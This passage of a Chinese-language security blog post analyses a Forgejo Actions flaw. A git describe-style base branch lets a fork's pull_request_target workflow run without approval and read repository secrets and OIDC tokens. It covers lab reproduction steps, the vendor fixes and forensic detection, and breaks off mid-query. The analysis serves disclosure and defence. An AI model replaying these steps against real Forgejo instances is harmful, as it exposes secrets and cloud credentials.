+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;$ git rev-parse --verify -q &amp;quot;refs/heads/main-1-g&amp;lt;sha&amp;gt;^&amp;#123;commit&amp;#125;&amp;quot; &amp;amp;&amp;amp; echo OK&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;OK&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$ git rev-parse --verify -q &amp;quot;refs/heads/main~0^&amp;#123;commit&amp;#125;&amp;quot; &amp;amp;&amp;amp; echo OK&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;OK&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$ git rev-parse --verify -q &amp;quot;refs/heads/&amp;lt;裸 40 位 sha&amp;gt;&amp;quot; &amp;amp;&amp;amp; echo OK   # 无输出，失败&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$ git rev-parse --verify -q &amp;quot;refs/heads/refs/pull/1/head&amp;quot; &amp;amp;&amp;amp; echo OK # 无输出，失败&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;git 的 describe-name 解析规则是  &lt;code&gt;&amp;lt;任意前缀&amp;gt;-&amp;lt;数字&amp;gt;-g&amp;lt;hex&amp;gt;&lt;/code&gt; ，只要 hex 是仓库里存在的 commit，它就解析到那个 commit；前缀部分甚至不需要是真实分支（ &lt;code&gt;foo-1-g&amp;lt;sha&amp;gt;&lt;/code&gt;  同样通过）。这解释了为什么公开分析里都是 describe 形态：裸 SHA 能过  &lt;code&gt;IsCommitExist&lt;/code&gt; （同样是  &lt;code&gt;cat-file -e&lt;/code&gt; ），但拼成  &lt;code&gt;refs/heads/&amp;lt;sha&amp;gt;&lt;/code&gt;  后解析失败， &lt;code&gt;GetCommit&lt;/code&gt;  直接报错、不产生 run； &lt;code&gt;refs/pull/N/head&lt;/code&gt;  同理。 &lt;code&gt;main~0&lt;/code&gt; 、 &lt;code&gt;main^0&lt;/code&gt;  这类指向 base 历史的表达式也能过，但指向的 commit 必须本身带恶意 workflow，只有 describe 能把 base 指到攻击者刚种进  &lt;code&gt;refs/pull/1/head&lt;/code&gt;  的 commit 上。&lt;/p&gt;
+&lt;p&gt;15.0.15 的修法是把  &lt;code&gt;IsBranchExist&lt;/code&gt;  换成  &lt;code&gt;git show-ref --verify --quiet refs/heads/&amp;lt;name&amp;gt;&lt;/code&gt; —— 精确匹配，不再经过 revision 解析。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798149336074-v36em-img-1798149336074.png?v=1&#34; alt=&#34;ref 解析状态机&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;入口面web-与-api-同源被绕过的是审批那道门&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#入口面web-与-api-同源被绕过的是审批那道门&#34;&gt;#&lt;/a&gt; 入口面：Web 与 API 同源，被绕过的是审批那道门&lt;/h2&gt;
+&lt;p&gt;Web 比较 / 建 PR 的  &lt;code&gt;routers/web/repo/compare.go:311-316&lt;/code&gt;  和 API 的  &lt;code&gt;routers/api/v1/repo/pull.go:1119-1122&lt;/code&gt;  是同一段三元判断（ &lt;code&gt;IsCommitExist&lt;/code&gt; 、 &lt;code&gt;IsBranchExist&lt;/code&gt; 、 &lt;code&gt;IsTagExist&lt;/code&gt; ），没有哪边更宽。差异只在鉴权：Web 的 POST 只要登录 +  &lt;code&gt;reqRepoPullsReader&lt;/code&gt; （pulls 读权限）+ CSRF；API 的 POST 在  &lt;code&gt;tokenRequiresScopes(Repository)&lt;/code&gt;  组里，要一个  &lt;code&gt;write:repository&lt;/code&gt;  scope 的 token—— 任何用户都能给自己建。Web 页面那层  &lt;code&gt;PageIsComparePull&lt;/code&gt;  也没用： &lt;code&gt;routers/web/repo/pull.go:1602&lt;/code&gt;  直接写死  &lt;code&gt;true&lt;/code&gt; ，不读比较页的结果。&lt;/p&gt;
+&lt;p&gt;真正被这条链绕过的是 fork 审批。 &lt;code&gt;notifier_helper.go:258-281&lt;/code&gt;  扫 baseCommit 上的  &lt;code&gt;pull_request_target&lt;/code&gt;  workflow，append 进  &lt;code&gt;detectedWorkflows&lt;/code&gt;  时没有设置  &lt;code&gt;NeedApproval&lt;/code&gt; （零值 false）； &lt;code&gt;setRunTrustForPullRequest&lt;/code&gt; （ &lt;code&gt;trust.go:153&lt;/code&gt; ）把  &lt;code&gt;run.NeedApproval&lt;/code&gt;  写成 false； &lt;code&gt;models/actions/run.go:433&lt;/code&gt;  看到 false 直接建 job。正常未受信任的 fork 作者走的是  &lt;code&gt;trust.go:110&lt;/code&gt; ， &lt;code&gt;NeedApproval=true&lt;/code&gt; ，run 会卡住等维护者点批准。实测里  &lt;code&gt;need_approval=0&lt;/code&gt; 、 &lt;code&gt;approved_by=0&lt;/code&gt; ，没有任何人批过。&lt;/p&gt;
+&lt;p&gt;外带边界： &lt;code&gt;services/actions/secret.go:43-49&lt;/code&gt;  对 fork PR 本应返回空 secret，唯独  &lt;code&gt;trigger_event == pull_request_target&lt;/code&gt;  放行， &lt;code&gt;FetchActionSecrets&lt;/code&gt;  把 owner 级 + repo 级 secret 全解出来；同文件 20-26 行还会把  &lt;code&gt;GITHUB_TOKEN&lt;/code&gt; / &lt;code&gt;FORGEJO_TOKEN&lt;/code&gt;  追加进去。这个 token 是 ActionsUser token， &lt;code&gt;Scope()=None&lt;/code&gt; ，但  &lt;code&gt;RepoAccess&lt;/code&gt;  中间件把它锁在本 repo，fork PR 映射成  &lt;code&gt;AccessModeRead&lt;/code&gt; —— 能读、不能写，去别的 repo 是 404。最远的一环是 OIDC： &lt;code&gt;services/actions/task.go:169-172&lt;/code&gt;  的「fork 关 OIDC」判断显式排除了  &lt;code&gt;pull_request_target&lt;/code&gt; ，workflow 里打开  &lt;code&gt;enable-openid-connect: true&lt;/code&gt;  就能申请  &lt;code&gt;id_token&lt;/code&gt; （注意 Forgejo 的开关读的是这个字段，写 GitHub 风格的  &lt;code&gt;permissions: id-token: write&lt;/code&gt;  没有用，后面有实测），仓库如果配了云 OIDC 信任，这里可以直接换云凭据。&lt;/p&gt;
+&lt;p&gt;外带通道对照：&lt;/p&gt;
+&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;通道&lt;/th&gt;
+&lt;th&gt;放行条件&lt;/th&gt;
+&lt;th&gt;结果&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;repo / owner secrets&lt;/td&gt;
+&lt;td&gt;&lt;code&gt;trigger_event == pull_request_target&lt;/code&gt; ，fork PR 也放行（ &lt;code&gt;services/actions/secret.go:43-49&lt;/code&gt; ）&lt;/td&gt;
+&lt;td&gt;实测： &lt;code&gt;FLAG&lt;/code&gt;  落盘&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;GITHUB_TOKEN&lt;/code&gt;  /  &lt;code&gt;FORGEJO_TOKEN&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;同 run 的  &lt;code&gt;task.Token&lt;/code&gt; ； &lt;code&gt;Scope()=None&lt;/code&gt; ， &lt;code&gt;RepoAccess&lt;/code&gt;  锁本仓库，fork 映射成只读（ &lt;code&gt;repo_access.go:29-36&lt;/code&gt; ）&lt;/td&gt;
+&lt;td&gt;代码边界：能读本仓库、不能写、去别库 404&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;OIDC  &lt;code&gt;id_token&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;workflow 顶层 &lt;strong&gt; &lt;code&gt;enable-openid-connect: true&lt;/code&gt; &lt;/strong&gt;；写 GitHub 风格的  &lt;code&gt;permissions: id-token: write&lt;/code&gt;  &lt;strong&gt;无效&lt;/strong&gt;（URL 是空的）&lt;/td&gt;
+&lt;td&gt;实测：HTTP 200，1440 字符 RS256 JWT， &lt;code&gt;sub=repo:fjadmin/fjlab:ref:refs/heads/main-1-g…&lt;/code&gt;&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;p&gt;网页路径实测（另起的 15.0.14 实例，SQLite，127.0.0.1:3018）：fork 里推 pwn（ &lt;code&gt;C1=237438fa1eb4…&lt;/code&gt; ，含  &lt;code&gt;.forgejo/workflows/pwn.yml&lt;/code&gt; ）和 pwn2（ &lt;code&gt;C2=8ae311e5d5c6…&lt;/code&gt; ），API 开 PR #1（base=main, head=attacker:pwn）后  &lt;code&gt;refs/pull/1/head=C1&lt;/code&gt; ；attacker 登录后打开  &lt;code&gt;/fjadmin/fjlab/compare/main-1-g&amp;lt;C1&amp;gt;...attacker:pwn2&lt;/code&gt; ，页面直接出 “New pull request” 按钮，表单 action 就是该 compare URL、标题预填 pwn2；提交表单（不带任何 API token）→  &lt;code&gt;200 &amp;#123;&amp;quot;redirect&amp;quot;:&amp;quot;/fjadmin/fjlab/pulls/2&amp;quot;&amp;#125;&lt;/code&gt; ，PR #2 建成， &lt;code&gt;base.ref=main-1-g237438fa1eb49a23aaa6f9cd3d0ec46cce0088f4&lt;/code&gt; 、 &lt;code&gt;merge_base=C1&lt;/code&gt; 。action_run 与 API 靶场一致： &lt;code&gt;workflow_id=pwn.yml&lt;/code&gt; 、 &lt;code&gt;trigger_event=pull_request_target&lt;/code&gt; 、 &lt;code&gt;ref=refs/pull/2/head&lt;/code&gt; 、 &lt;code&gt;commit_sha=C2&lt;/code&gt; 、 &lt;code&gt;workflow_source_commit=C1&lt;/code&gt; 、 &lt;code&gt;is_fork_pull_request=1&lt;/code&gt; 、 &lt;code&gt;need_approval=0&lt;/code&gt; 、 &lt;code&gt;approved_by=0&lt;/code&gt; （无 runner，status=5 waiting）； &lt;code&gt;git show-ref&lt;/code&gt;  只有  &lt;code&gt;refs/heads/main&lt;/code&gt;  和  &lt;code&gt;refs/pull/1/head&lt;/code&gt; 、 &lt;code&gt;refs/pull/2/head&lt;/code&gt; ， &lt;code&gt;refs/heads/main-1-g*&lt;/code&gt;  0 条。也就是说攻击者连 API 都不用调，浏览器点一下按钮就能把 PR 建出来。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798150454627-j5x8v-img-1798150454627.png?v=2&#34; alt=&#34;入口对照与边界表&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;四版本矩阵&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#四版本矩阵&#34;&gt;#&lt;/a&gt; 四版本矩阵&lt;/h2&gt;
+&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;版本&lt;/th&gt;
+&lt;th&gt;PR base=describe&lt;/th&gt;
+&lt;th&gt;merge_base&lt;/th&gt;
+&lt;th&gt;action_run&lt;/th&gt;
+&lt;th&gt;pull_request_target 执行&lt;/th&gt;
+&lt;th&gt;拦截点&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;15.0.14&lt;/td&gt;
+&lt;td&gt;201 接受&lt;/td&gt;
+&lt;td&gt;= C1&lt;/td&gt;
+&lt;td&gt;建， &lt;code&gt;workflow_source_commit&lt;/code&gt; =C1&lt;/td&gt;
+&lt;td&gt;success，secret 落盘&lt;/td&gt;
+&lt;td&gt;无&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;15.0.15&lt;/td&gt;
+&lt;td&gt;422 拒绝&lt;/td&gt;
+&lt;td&gt;—&lt;/td&gt;
+&lt;td&gt;无&lt;/td&gt;
+&lt;td&gt;—&lt;/td&gt;
+&lt;td&gt;PR 创建时&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;17.0.4&lt;/td&gt;
+&lt;td&gt;201 接受&lt;/td&gt;
+&lt;td&gt;= C1&lt;/td&gt;
+&lt;td&gt;建， &lt;code&gt;workflow_source_commit&lt;/code&gt; =C1&lt;/td&gt;
+&lt;td&gt;success，secret 落盘&lt;/td&gt;
+&lt;td&gt;无&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;17.0.5&lt;/td&gt;
+&lt;td&gt;422 拒绝&lt;/td&gt;
+&lt;td&gt;—&lt;/td&gt;
+&lt;td&gt;无&lt;/td&gt;
+&lt;td&gt;—&lt;/td&gt;
+&lt;td&gt;PR 创建时&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;p&gt;15.0.15 的 422 响应体：&lt;/p&gt;
+&lt;figure class=&#34;highlight json&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;message&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;base \&amp;quot;main-1-g26fd96ac38bbd9ea9f2bbcd54e48dfc16209fc3f\&amp;quot;: reference is not a branch&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;url&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;http://127.0.0.1:3015/api/swagger&amp;quot;&lt;/span&gt;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;17.0.5 同款：&lt;/p&gt;
+&lt;figure class=&#34;highlight json&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;message&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;base \&amp;quot;main-1-g41e7920fd029f762d16a1749330f39b17bfce65f\&amp;quot;: reference is not a branch&amp;quot;&lt;/span&gt;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;值得注意的是拦截发生在  &lt;code&gt;services/pull/pull.go:73-75&lt;/code&gt;  的  &lt;code&gt;NewPullRequest&lt;/code&gt;  里新增的  &lt;code&gt;if !baseGitRepo.IsBranchExist(pr.BaseBranch) &amp;#123; return ErrBaseIsNotBranch &amp;#125;&lt;/code&gt; ，由  &lt;code&gt;routers/api/v1/repo/pull.go&lt;/code&gt;  映射成 422；Web 侧同一层被拦时走  &lt;code&gt;routers/web/repo/pull.go:1696-1697&lt;/code&gt;  的  &lt;code&gt;ErrBaseIsNotBranch&lt;/code&gt;  分支，返回 HTTP 400。API 入口那段  &lt;code&gt;IsCommitExist/IsBranchExist/IsTagExist&lt;/code&gt;  三连检查在 15.0.15 里原样保留 ——describe 形态照样能过  &lt;code&gt;cat-file -e&lt;/code&gt; ，真正拦下的是 service 层。 &lt;code&gt;notifier_helper.go&lt;/code&gt;  还加了第二道  &lt;code&gt;git.IsBranchExist&lt;/code&gt;  校验，防的是历史遗留 PR 或 base 分支被改名 / 删除的旧状态。&lt;/p&gt;
+&lt;p&gt;:::note warning 修复点&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;code&gt;modules/git/repo_branch.go:24&lt;/code&gt; ： &lt;code&gt;IsBranchExist&lt;/code&gt;  从  &lt;code&gt;cat-file --batch-check&lt;/code&gt;  改成  &lt;code&gt;git show-ref --verify --quiet&lt;/code&gt;&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;services/pull/pull.go:73-75&lt;/code&gt; ： &lt;code&gt;NewPullRequest&lt;/code&gt;  增加  &lt;code&gt;ErrBaseIsNotBranch&lt;/code&gt;&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;services/actions/notifier_helper.go:271-278&lt;/code&gt; ：检测 workflow 前再校验一次 base 是不是真分支&lt;br /&gt;
+:::&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798150064428-l4e6v-img-1798150064428.png&#34; alt=&#34;四版本矩阵实测&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;must-be-allowed-to-run-jobs到底在说什么&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#must-be-allowed-to-run-jobs到底在说什么&#34;&gt;#&lt;/a&gt; 「must be allowed to run jobs」到底在说什么&lt;/h2&gt;
+&lt;p&gt;公告 #66 那句括号里的话，落到 15.0.14 的代码里就是五道闸门，按 Notify 的执行顺序排：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;实例级  &lt;code&gt;[actions] ENABLED&lt;/code&gt; &lt;/strong&gt;： &lt;code&gt;modules/setting/actions.go:35&lt;/code&gt;  的结构体字面量写死  &lt;code&gt;Enabled: true&lt;/code&gt; ，配置文件里不写这一项也是开着的；设成 false 时  &lt;code&gt;modules/setting/repository.go:334-336&lt;/code&gt;  会把  &lt;code&gt;repo.actions&lt;/code&gt;  塞进  &lt;code&gt;DisabledRepoUnits&lt;/code&gt; ， &lt;code&gt;notifier_helper.go:155-160&lt;/code&gt;  直接 return。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;仓库级 Actions unit&lt;/strong&gt;： &lt;code&gt;models/unit/unit.go:89&lt;/code&gt;  的  &lt;code&gt;DefaultRepoUnits&lt;/code&gt;  里就有  &lt;code&gt;TypeActions&lt;/code&gt; ，新建普通仓库默认带；仓库没有这个 unit 时  &lt;code&gt;notifier_helper.go:163-165&lt;/code&gt;  早退。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;仓库级 workflow 黑名单&lt;/strong&gt;： &lt;code&gt;models/repo/repo_unit.go:223-237&lt;/code&gt;  的  &lt;code&gt;ActionsConfig.DisabledWorkflows&lt;/code&gt; 。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;skip-ci 串&lt;/strong&gt;：默认  &lt;code&gt;[skip ci] [ci skip] [no ci] [skip actions] [actions skip]&lt;/code&gt; ，PR 标题或 commit message 命中就跳（ &lt;code&gt;notifier_helper.go:330-351&lt;/code&gt; ）。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;fork 首次贡献者审批&lt;/strong&gt;： &lt;code&gt;services/actions/trust.go:80&lt;/code&gt;  的  &lt;code&gt;getPullRequestCommitAndApproval&lt;/code&gt; ，陌生人 PR 本该拿  &lt;code&gt;NeedApproval&lt;/code&gt;  → run 卡  &lt;code&gt;StatusBlocked&lt;/code&gt;  等维护者点批准。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;前两道解释了公告为什么敢写「affecting all Forgejo instances」：15.0.14 的 Actions 默认就是开的，新仓库默认也带 Actions unit，管理员一个字都不用改就在射程里。要满足的其实只剩一句 —— 攻击者得能对这个仓库开 PR（公开仓库任意登录用户都行），并且有一个 runner 在线领单。&lt;/p&gt;
+&lt;p&gt;第五道闸门在漏洞路径上直接失效。 &lt;code&gt;notifier_helper.go:291-296&lt;/code&gt;  那个  &lt;code&gt;for _, wf := range workflows &amp;#123; wf.NeedApproval = pullRequestNeedApproval &amp;#125;&lt;/code&gt;  只给 &lt;strong&gt;head 侧&lt;/strong&gt;检出的 workflows 打标；从  &lt;code&gt;baseWorkflows&lt;/code&gt;  里挑出来的  &lt;code&gt;pull_request_target&lt;/code&gt;  那条（ &lt;code&gt;notifier_helper.go:278&lt;/code&gt;  就 append 进  &lt;code&gt;detectedWorkflows&lt;/code&gt;  了）是另一个 slice 的对象， &lt;code&gt;NeedApproval&lt;/code&gt;  保持零值（ &lt;code&gt;models/actions/run.go:346-351&lt;/code&gt; ， &lt;code&gt;DoesNotNeedApproval = false&lt;/code&gt; ）。实测 run 1 就是  &lt;code&gt;need_approval=0, approved_by=0&lt;/code&gt; ，陌生 attacker 的 PR 没经任何批准就把 job 跑完、secret 落盘。同一个坑还有一处： &lt;code&gt;IsWorkflowDisabled&lt;/code&gt;  的黑名单只在末尾  &lt;code&gt;for _, wf := range workflows&lt;/code&gt; （ &lt;code&gt;notifier_helper.go:298&lt;/code&gt; ）那一圈查，base 侧来的那条也绕过去了。&lt;/p&gt;
+&lt;p&gt;secrets 的边界写在  &lt;code&gt;services/actions/secret.go:43&lt;/code&gt; ：fork PR 一律返回  &lt;code&gt;&amp;#123;&amp;#125;&lt;/code&gt; ，唯独  &lt;code&gt;TriggerEvent == pull_request_target&lt;/code&gt;  例外。源码注释原话是 “they could access the secrets because they will run in the context of the base branch”—— 这次漏洞打穿的正是这句假设。&lt;/p&gt;
+&lt;h2 id=&#34;取证面一次利用在库里留下什么&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#取证面一次利用在库里留下什么&#34;&gt;#&lt;/a&gt; 取证面：一次利用在库里留下什么&lt;/h2&gt;
+&lt;p&gt;用本地 15.0.14 靶场（SQLite，attacker 是普通用户）取到的真实记录，四处能对上：&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;1） &lt;code&gt;pull_request.base_branch&lt;/code&gt;  存的就是那个 describe 串。&lt;/strong&gt; PR #2 的  &lt;code&gt;base_branch = main-1-ge090b0325c80e9400a1994c0f1ddfb1061e0cfe6&lt;/code&gt; ， &lt;code&gt;head_branch = pwn2&lt;/code&gt; ， &lt;code&gt;merge_base = e090b0…&lt;/code&gt; （= 攻击者 commit C1）。而  &lt;code&gt;git show-ref&lt;/code&gt;  里  &lt;code&gt;refs/heads/main-1-g*&lt;/code&gt;  命中 0 条 —— 这名字从来就不是一个分支。&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;2） &lt;code&gt;action_run&lt;/code&gt;  的六件套（run id=1）：&lt;/strong&gt;&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;code&gt;event = pull_request&lt;/code&gt; ， &lt;code&gt;trigger_event = pull_request_target&lt;/code&gt;&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;ref = refs/pull/2/head&lt;/code&gt; ， &lt;code&gt;commit_sha = 23f6200…&lt;/code&gt; （PR head）&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;workflow_source_commit = e090b0…&lt;/code&gt; （C1，攻击者 commit）&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;is_fork_pull_request = 1&lt;/code&gt; ， &lt;code&gt;need_approval = 0&lt;/code&gt; ， &lt;code&gt;approved_by = 0&lt;/code&gt; ， &lt;code&gt;status = 1&lt;/code&gt; （success）&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;&lt;code&gt;workflow_source_commit&lt;/code&gt;  的字段注释（ &lt;code&gt;models/actions/run.go:59&lt;/code&gt; ）说：平时 NULL 表示与  &lt;code&gt;commit_sha&lt;/code&gt;  相同，只有  &lt;code&gt;pull_request_target&lt;/code&gt;  才写「执行时 base 分支的 commit」。对照组把这句补全了 —— 正常 PRT（run id=3，base=main）写的是 main 的 commit  &lt;code&gt;0644cdb…&lt;/code&gt; ，不是 NULL；真正 NULL 的是  &lt;code&gt;pull_request&lt;/code&gt;  事件、workflow 在 head 的那条 run（id=8， &lt;code&gt;need_approval=1&lt;/code&gt; ， &lt;code&gt;status=5&lt;/code&gt;  等审批）。所以定罪信号不是「这一列非空」，而是「这一列是个不在任何分支上的 commit」。&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;3） &lt;code&gt;action_run_job.workflow_payload&lt;/code&gt; &lt;/strong&gt; 503 字节，开头就是攻击者 workflow 原文（ &lt;code&gt;name: pwn\n&amp;quot;on&amp;quot;: pull_request_target\njobs:\n    leak:…&lt;/code&gt; ）——job 定义直接入库，事后取证不用去翻 git 对象。&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;4）run 的 github context：&lt;/strong&gt;&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;GITHUB_REF=refs/heads/main-1-ge090b0325c80e9400a1994c0f1ddfb1061e0cfe6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GITHUB_SHA=e090b0325c80e9400a1994c0f1ddfb1061e0cfe6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GITHUB_BASE_REF=main-1-gffa3734fecf1e06fc1a1b3008af774e0e132d861&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GITHUB_HEAD_REF=pwn4&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;来源是  &lt;code&gt;services/actions/context.go:36-38&lt;/code&gt; ： &lt;code&gt;TriggerEvent == pull_request_target&lt;/code&gt;  时  &lt;code&gt;ref = BranchPrefix + base.name&lt;/code&gt; 、 &lt;code&gt;sha = base.sha&lt;/code&gt; 。日志里  &lt;code&gt;LEAK_SECRET=***&lt;/code&gt;  是自动打码的，但 job 以 root 跑，落盘文件实读 =  &lt;code&gt;FLAG_secret_&amp;lt;redacted&amp;gt;&lt;/code&gt; 。&lt;/p&gt;
+&lt;p&gt;一条检测 SQL（SQLite 语法，其它库把  &lt;code&gt;GLOB&lt;/code&gt;  换成  &lt;code&gt;LIKE&lt;/code&gt; ）：&lt;/p&gt;
+&lt;figure class=&#34;highlight sql&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;SELECT&lt;/span&gt; r.id, r.&lt;span class=&#34;string&#34;&gt;&amp;quot;index&amp;quot;&lt;/span&gt;, r.workflow_id, r.ref,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;       &lt;span class=&#34;keyword&#34;&gt;substr&lt;/span&gt;(r.commit_sha,&lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;,&lt;span class=&#34;number&#34;&gt;12&lt;/span&gt;) &lt;span class=&#34;keyword&#34;&gt;AS&lt;/span&gt; head_sha,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;       &lt;span class=&#34;keyword&#34;&gt;substr&lt;/span&gt;(r.workflow_source_commit,&lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;,&lt;span class=&#34;number&#34;&gt;12&lt;/span&gt;) &lt;span class=&#34;keyword&#34;&gt;AS&lt;/span&gt; wf_src,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;       r.is_fork_pull_request, r.need_approval, r.approved_by, r.status,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;       p.base_branch&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;FROM&lt;/span&gt; action_run r &lt;span class=&#34;keyword&#34;&gt;JOIN&lt;/span&gt; pull_request p &lt;span class=&#34;keyword&#34;&gt;ON&lt;/span&gt; p.id = r.pull_request_id&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span 